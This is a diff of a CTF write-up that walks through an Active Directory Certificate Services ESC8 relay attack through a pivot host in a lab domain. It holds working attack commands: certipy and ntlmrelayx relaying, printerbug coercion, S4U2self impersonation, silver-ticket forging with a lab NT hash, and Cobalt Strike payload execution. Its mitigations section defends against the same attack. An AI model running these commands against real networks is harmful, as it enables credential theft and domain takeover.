@@ -1,6 +1,7 @@
 ---
 title: "SINCON CTF 2025: All Too Relayxing"
 list_title: "SINCON 2025 Conference CTF (Part 1: ADCS ESC8)"
+description: "Exploiting ADCS ESC8 from a pivot in a restrictive environment by temporarily unbinding SMB ports, from the SINCON 2025 CTF."
 authors: [zavier]
 ---
 
@@ -16,13 +17,9 @@ I found this part of the CTF especially interesting and worth sharing because it
 <button class="toc-toggle" onclick="toggleToc()">Table of Contents</button>
 <div class="toc-content" id="tocContent">
 <ol>
-<li>
-<a href="#introduction">Introduction</a>
-<ul>
+<li><a href="#introduction">Introduction</a></li>
 <li><a href="#context">Context</a></li>
 <li><a href="#network-topology">Network Topology</a></li>
-</ul>
-</li>
 <li>
 <a href="#pivots-and-c2">Pivots and C2</a>
 <ul>
@@ -32,12 +29,8 @@ I found this part of the CTF especially interesting and worth sharing because it
 <li><a href="#enumerating-esc8">Enumerating ESC8</a></li>
 <li><a href="#esc8-a-tldr">ESC8, a TLDR</a></li>
 <li><a href="#why-esc8-exists">Why ESC8 Exists</a></li>
-<li>
-<a href="#challenges-in-restricted-environment">Challenges in Restricted Environment</a>
-<ul>
+<li><a href="#challenges-in-restricted-environment">Challenges in Restricted Environment</a></li>
 <li><a href="#smb-unbinding">SMB Unbinding</a></li>
-</ul>
-</li>
 <li><a href="#u2u2self">U2U2Self</a></li>
 <li>
 <a href="#exploiting-esc8">Exploiting ESC8</a>
@@ -45,8 +38,6 @@ I found this part of the CTF especially interesting and worth sharing because it
 <li><a href="#smb-coercion">SMB Coercion</a></li>
 <li><a href="#relay-to-ca">Relay to CA</a></li>
 <li><a href="#exchanging-for-ntlm">Exchanging for NTLM</a></li>
-</ul>
-</li>
 <li>
 <a href="#logon-dilemma">Logon Dilemma</a>
 <ul>
@@ -55,6 +46,8 @@ I found this part of the CTF especially interesting and worth sharing because it
 </ul>
 </li>
 <li><a href="#how-about-users">How about Users?</a></li>
+</ul>
+</li>
 <li>
 <a href="#mitigations">Mitigations</a>
 <ul>
@@ -67,6 +60,7 @@ I found this part of the CTF especially interesting and worth sharing because it
 <li><a href="#disabling-spooler-service">Disabling Spooler Service</a></li>
 <li><a href="#rpc-filters">RPC Filters</a></li>
 <li><a href="#network-segmentation">Network Segmentation</a></li>
+<li><a href="#conclusion">Conclusion</a></li>
 </ul>
 </li>
 </ol>
@@ -100,7 +94,7 @@ From Flag 7, we'll obtain the credentials for the `JESS\Doros_ARCHIVON` user fro
 
 ## Network Topology
 
-![](../assets/img/sincon/scenario.jpg)
+![Network diagram of jess.kingdom: TABULARIUM and SCRIPTORIUM marked pwned, PORTICUS still uncompromised behind a firewall](../assets/img/sincon/scenario.jpg)
 
 The internal machines (`SCRIPTORIUM` and `PORTICUS`) are unable to directly communicate with our machine due to the firewall rules in place and similarly, we are unable to directly communicate with them. This is a common scenario where we'll need to pivot through a compromised machine to access other machines in the network.
 
@@ -110,13 +104,13 @@ The internal machines (`SCRIPTORIUM` and `PORTICUS`) are unable to directly comm
 
 We're able to verify that our backdoored user is a local administrator to `TABULARIUM` by running the following command:
 
-![](../assets/img/sincon/1.PNG)
+![NetExec running whoami on TABULARIUM as local user gatari, with Pwn3d! confirming local administrator access](../assets/img/sincon/1.PNG)
 
 The presence of the `(Pwn3d!)` message indicates that the authenticated user is a local administrator, note that this is a local user and not a domain user.
 
 After connecting to the Wi-Fi access point, you will be assigned an IP address in the `10.3.99.0/24` range, which is accessible via the `TABULARIUM` machine. We can verify this by pinging our IP address from `TABULARIUM` (in this case, it is `10.3.99.2`):
 
-![](../assets/img/sincon/6f45c04c0ebf3d7847e4168839484f9a.png)
+![NetExec running ping from TABULARIUM to the attacker at 10.3.99.2, with all four replies received](../assets/img/sincon/6f45c04c0ebf3d7847e4168839484f9a.png)
 
 ### Command and Control (C2)
 
@@ -124,15 +118,15 @@ To establish a C2 channel, we'll be using [Cobalt Strike](https://www.cobaltstri
 
 After setting up our listener and generating payloads, we can upload the payload onto `TABULARIUM`:
 
-![](../assets/img/sincon/66e18bee38a61b4eb7bdb45d8f72ab5e.png)
+![NetExec uploading the http_x64.exe payload to the Windows Tasks folder on TABULARIUM](../assets/img/sincon/66e18bee38a61b4eb7bdb45d8f72ab5e.png)
 
 Execute via your preferred method, but if using `netexec` remember to run with `--no-output` to prevent it from blocking the tool:
 
-![](../assets/img/sincon/202986d9a40784585ff2df78730f75e7.png)
+![NetExec executing http_x64.exe on TABULARIUM via wmiexec with the --no-output flag](../assets/img/sincon/202986d9a40784585ff2df78730f75e7.png)
 
 After executing the payload, we can verify that we have a session established with `TABULARIUM`:
 
-![](../assets/img/sincon/bd64132ba6fc0d4ed8b81401bc0e544f.png)
+![Cobalt Strike graph view showing an active beacon on TABULARIUM running as gatari](../assets/img/sincon/bd64132ba6fc0d4ed8b81401bc0e544f.png)
 
 After obtaining a pivot point at `TABULARIUM`, we can use tunnel our traffic through the beacon channel with `socks5` to hit `SCRIPTORIUM` and `PORTICUS`. This is done by setting up a `socks5` proxy on the Cobalt Strike beacon:
 
@@ -144,13 +138,13 @@ After obtaining a pivot point at `TABULARIUM`, we can use tunnel our traffic thr
 
 We can verify that we can now access `SCRIPTORIUM`.
 
-![](../assets/img/sincon/102415ac014b7147d346639887433e6d.png)
+![NetExec through proxychains reaching SMB on SCRIPTORIUM at 10.3.20.21 via the SOCKS proxy on port 1081](../assets/img/sincon/102415ac014b7147d346639887433e6d.png)
 
 ## Enumerating ESC8
 
 Before this point, there have been no (intended) attack paths that involve Active Directory Certificate Services (ADCS). However, we can see that ADCS is installed with the `DC-JESS-CA` Common Name (CN) and the `PALACE-DC.jess.kingdom` DC is the issuing CA.
 
-![](../assets/img/sincon/74d1631b646ad85df9c4bd8a52df1e79.png)
+![NetExec adcs module finding the PKI enrollment server PALACE-DC.jess.kingdom and the CA name DC-JESS-CA](../assets/img/sincon/74d1631b646ad85df9c4bd8a52df1e79.png)
 
 Using any domain user, we can enumerate for enabled Certificate Templates and generic vulnerabilities (`ESC`) using [certipy](https://github.com/ly4k/Certipy):
 
@@ -158,7 +152,7 @@ Using any domain user, we can enumerate for enabled Certificate Templates and ge
 certipy find -u 'Doros_ARCHIVON' -p 'bO3n21E6rc' -target 'PALACE-DC.jess.kingdom' -stdout -vulnerable
 ```
 
-![](../assets/img/sincon/a77799cc3d4f7ac47702322a3f16cc13.png)
+![Certipy output for DC-JESS-CA flagging ESC8 because web enrollment is enabled over HTTP](../assets/img/sincon/a77799cc3d4f7ac47702322a3f16cc13.png)
 
 ## ESC8, a TLDR
 
@@ -168,7 +162,7 @@ It is also worth nothing that both the default `User` and `Machine` templates ar
 
 However, authentication is only supported by some EKUs (i.e. `Client Authentication`, `PKINIT Client Authentication`, `Smart Card Logon`, etc.).
 
-![](../assets/img/sincon/ESC8.png)
+![ESC8 diagram: victim SMB authentication is coerced to the attacker, who relays it to the web enrollment endpoint on PALACE-DC](../assets/img/sincon/ESC8.png)
 
 Unlike protocols such as `SMB` and `LDAP` that support signing, the `HTTP` protocol does *not* have support for signing `NTLM` authentication so the attacker can relay any NTLM authentication to the `HTTP` web endpoint. As such, this attack is possible regardless of the signing configuration of the domain.
 
@@ -189,11 +183,11 @@ Mitigations, and additional caveats will be discussed later, but for now, let's 
 
 If you recall from the network topology diagram from earlier, the `SCRIPTORIUM` and `PORTICUS` machines are unable to directly communicate with our machine due to the firewall rules in place. This means that we cannot coerce authentication from either of these machines to our listener, and relay it to the CA directly.
 
-![](../assets/img/sincon/scenario.jpg)
+![Network diagram of jess.kingdom: TABULARIUM and SCRIPTORIUM marked pwned, PORTICUS still uncompromised behind a firewall](../assets/img/sincon/scenario.jpg)
 
 Instead, we'll need to use `TABULARIUM` as a pivot point to relay the authentication from `SCRIPTORIUM` or `PORTICUS` to our listener.
 
-![](../assets/img/sincon/ESC8-2.jpg)
+![Relay diagram: SCRIPTORIUM authenticates to TABULARIUM, which forwards SMB to the attacker for relay to PALACE-DC](../assets/img/sincon/ESC8-2.jpg)
 
 ## SMB Unbinding
 
@@ -316,7 +310,7 @@ This can be verified by running a `curl` against ourselves at `TCP/445` and catc
 #< CLIXML
 ```
 
-![](../assets/img/sincon/75f6b26be3a4ae9c2ca2d090d05ca231.png)
+![Netcat listener on port 445 receiving the forwarded PowerShell HTTP GET request from TABULARIUM](../assets/img/sincon/75f6b26be3a4ae9c2ca2d090d05ca231.png)
 
 ## U2U2Self
 
@@ -341,7 +335,7 @@ In default installations of Windows Server, the Spooler service is installed and
 
 We can call this function remotely with [printerbug.py](https://github.com/dirkjanm/krbrelayx/blob/master/printerbug.py) to coerce authentication from `SCRIPTORUIM` to `TABULARIUM`:
 
-![](../assets/img/sincon/a348c46268ddf675c946398b7f0035d5.png)
+![printerbug.py through proxychains triggering an RPC backconnect from SCRIPTORIUM to TABULARIUM](../assets/img/sincon/a348c46268ddf675c946398b7f0035d5.png)
 
 ### Relay to CA
 
@@ -351,19 +345,19 @@ We'll use [ntlmrelayx.py](https://github.com/fortra/impacket/blob/master/example
 ntlmrelayx.py -t 'http://palace-dc.jess.kingdom/certsrv/certfnsh.asp' -smb2support --adcs --template 'Machine' --no-http-server
 ```
 
-![](../assets/img/sincon/59e5e32dd8ff6d948f302db91f4c153e.png)
+![ntlmrelayx.py relaying SCRIPTORIUM$ to the CA web endpoint and saving the certificate as SCRIPTORIUM$.pfx](../assets/img/sincon/59e5e32dd8ff6d948f302db91f4c153e.png)
 
 ### Exchanging for NTLM
 
 We can use the obtained `SCRIPTORIUM$` certificate (named `SCRIPTORIUM$.pfx`) to authenticate to the DC and obtain the NTLM hash of the authenticating user. This is done by running the following command:
 
-![](../assets/img/sincon/b32ecb69363b199c8716d12326da89da.png)
+![Certipy auth using SCRIPTORIUM$.pfx to obtain a TGT and the NT hash of the SCRIPTORIUM$ account](../assets/img/sincon/b32ecb69363b199c8716d12326da89da.png)
 
 ### Logon Dilemma
 
 After obtaining the NTLM hash of `SCRIPTORIUM$`, we can use it to authenticate to `SCRIPTORIUM.jess.kingdom`. You'll find that you are indeed authenticated, however you don't have the `(Pwn3d!)` message.
 
-![](../assets/img/sincon/8067f029665756510cb023f07f604f6e.png)
+![NetExec authenticating to SCRIPTORIUM with the SCRIPTORIUM$ hash, successful but without the Pwn3d! marker](../assets/img/sincon/8067f029665756510cb023f07f604f6e.png)
 
 This is because computer accounts do not necessarily have local administrator access to themselves. There are 2 main workarounds to this:
 
@@ -380,7 +374,7 @@ Using the above protocol, we can obtain a service ticket for `cifs` service to o
 getST.py -self -impersonate 'Administrator' -altservice 'cifs/SCRIPTORIUM.jess.kingdom' 'jess.kingdom'/'SCRIPTORIUM$' -hashes ':cdc728e1aefc4e997d6d895fbbaec3f9'
 ```
 
-![](../assets/img/sincon/9c0ca9426cbef0a5ea09ef77a627e90c.png)
+![getST.py using S4U2self to save a cifs/SCRIPTORIUM service ticket impersonating Administrator](../assets/img/sincon/9c0ca9426cbef0a5ea09ef77a627e90c.png)
 
 The attributes of this ticket can also be found using `describeTicket.py`, which shows that is a valid ticket for the `cifs/SCRIPTORIUM.jess.kingdom` service, for the `Administrator` user in the `jess.kingdom` realm:
 
@@ -411,7 +405,7 @@ Impacket v0.13.0.dev0+20250516.105908.a63c652 - Copyright Fortra, LLC and its af
 
 And subsequently, this ticket can be used for Kerberos authentication to `SCRIPTORIUM` as `Administrator`:
 
-![](../assets/img/sincon/39aae768b3364999a85c609b84546775.png)
+![NetExec using the S4U2self ticket to access SCRIPTORIUM as Administrator, marked Pwn3d!](../assets/img/sincon/39aae768b3364999a85c609b84546775.png)
 
 #### Silver Ticket
 
@@ -421,7 +415,7 @@ Similarly, since `SCRIPTORIUM$` is technically a service account that services `
 ticketer.py -nthash 'cdc728e1aefc4e997d6d895fbbaec3f9' -domain-sid 'S-1-5-21-54816899-3316220569-2952399223' -domain 'jess.kingdom' -spn 'cifs/SCRIPTORIUM.jess.kingdom' -user-id 500 Administrator
 ```
 
-![](../assets/img/sincon/1c37216768894c03e2c40dd178c8e0e0.png)
+![ticketer.py forging a cifs/SCRIPTORIUM silver ticket for Administrator and saving it to Administrator.ccache](../assets/img/sincon/1c37216768894c03e2c40dd178c8e0e0.png)
 
 ```
 describeTicket.py Administrator.ccache 
@@ -450,7 +444,7 @@ Impacket v0.13.0.dev0+20250516.105908.a63c652 - Copyright Fortra, LLC and its af
 
 This ticket can be used for Kerberos authentication to `SCRIPTORIUM` as `Administrator`, exactly the same as before:
 
-![](../assets/img/sincon/b5cec9edfa607d1f5df3eb9aaf29f974.png)
+![NetExec using the forged silver ticket to access SCRIPTORIUM as Administrator, marked Pwn3d!](../assets/img/sincon/b5cec9edfa607d1f5df3eb9aaf29f974.png)
 
 Note that silver tickets can be forged entirely offline, and do not require any interaction with the domain controller. This is because the ticket is signed with the service account's NTLM hash, which we already have.
 
@@ -470,11 +464,11 @@ We'll also be using `certipy` for relaying user authentication, as I've had issu
 certipy relay -target 'PALACE-DC.jess.kingdom' -template 'User'
 ```
 
-![](../assets/img/sincon/10a8272479dad8fb8d9de32ee3b00fdf.png)
+![NetExec targeting TABULARIUM as Doros_ARCHIVON, with the responding host name highlighted as PALACE-DC](../assets/img/sincon/10a8272479dad8fb8d9de32ee3b00fdf.png)
 
 Note that the authentication target shows the CA, as it has been relayed via `TABULARIUM` =)
 
-![](../assets/img/sincon/523cd499c9e1be68d2dc4828eee7132c.png)
+![Certipy relay obtaining a User template certificate for Doros_ARCHIVON and saving it as doros_archivon.pfx](../assets/img/sincon/523cd499c9e1be68d2dc4828eee7132c.png)
 
 And similarly to before, we can obtain the NTLM hash of the user account by exchanging the certificate for a TGT:
 
@@ -508,9 +502,9 @@ The second mitigation approach is more practical, however, many individuals inco
 
 Consider the following example, where the `PALACE-DC.jess.kingdom` CA web endpoint is configured to use `HTTPS` but does not have `EPA` enabled. This was configured with reference to the official documentation: [here](https://learn.microsoft.com/en-us/archive/technet-wiki/12039.active-directory-certificate-services-ad-cs-error-in-order-to-complete-certificate-enrollment-the-web-site-for-the-ca-must-be-configured-to-use-https-authentication)
 
-![](../assets/img/sincon/85602aefecdf454d6e00f05aae6471bc.png)
+![IIS Manager site bindings on PALACE-DC showing only HTTPS on port 443 for the Default Web Site](../assets/img/sincon/85602aefecdf454d6e00f05aae6471bc.png)
 
-![](../assets/img/sincon/10037219e2ce864802b12162215858eb.png)
+![IIS Windows Authentication advanced settings with Extended Protection set to Off](../assets/img/sincon/10037219e2ce864802b12162215858eb.png)
 
 The same attack as before, with a slight modification to the `ntlmrelayx.py` command to use `HTTPS` instead of `HTTP` will still work:
 
@@ -518,11 +512,11 @@ The same attack as before, with a slight modification to the `ntlmrelayx.py` com
 ntlmrelayx.py -t 'https://palace-dc.jess.kingdom/certsrv/certfnsh.asp' -smb2support --adcs --template 'Machine' --no-http-server
 ```
 
-![](../assets/img/sincon/959f03db516b33e4a687951f522b34a5.png)
+![ntlmrelayx.py relaying SCRIPTORIUM$ to the HTTPS endpoint and still obtaining a certificate](../assets/img/sincon/959f03db516b33e4a687951f522b34a5.png)
 
 However, after setting "Extended Protection" to "Required" in the CA web enrollment configuration, the same attack will now fail.
 
-![](../assets/img/sincon/db248008204fea03c92434214b1940cf.png)
+![ntlmrelayx.py relay as SCRIPTORIUM$ to the HTTPS endpoint failing authentication](../assets/img/sincon/db248008204fea03c92434214b1940cf.png)
 
 ## Behind the Scenes
 
@@ -549,7 +543,7 @@ If you attempt to perform the attack with another machine, for example: `KNIGHT-
 
 This occurs because the `Spooler` service is not running on `KNIGHT-HALL`, and thus the problematic RPC methods cannot be called.
 
-![](../assets/img/sincon/ec464b5e9ccf44442a19441eac8ec9d6.png)
+![PowerShell Get-Service output showing the Print Spooler service is stopped](../assets/img/sincon/ec464b5e9ccf44442a19441eac8ec9d6.png)
 
 ### RPC Filters
 
@@ -559,7 +553,7 @@ To mitigate this, we applied an extremely restrictive RPC filter on all domain-j
 
 For example, consider the following RPC filter rule that blocks all inbound requests with the protocol UUID `c681d488-d850-11d0-8c52-00c04fd90f7e`:
 
-![](../assets/img/sincon/1101b332ea15c35b3c9521939a3ded7d.png)
+![RPC filter details showing a block action with one condition matching the MS-EFSR interface UUID](../assets/img/sincon/1101b332ea15c35b3c9521939a3ded7d.png)
 
 The protocol UUID: `c681d488-d850-11d0-8c52-00c04fd90f7e` corresponds to the [`MS-EFSR` protocol](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-efsr/403c7ae0-1a3a-4e96-8efc-54e79a2cc451) which contains a set of RPC methods (`EfsRpcOpenFileRaw`, etc.) that can be used to coerce authentication via `EFS` - this is meant to prevent `PetitPotam`.
 
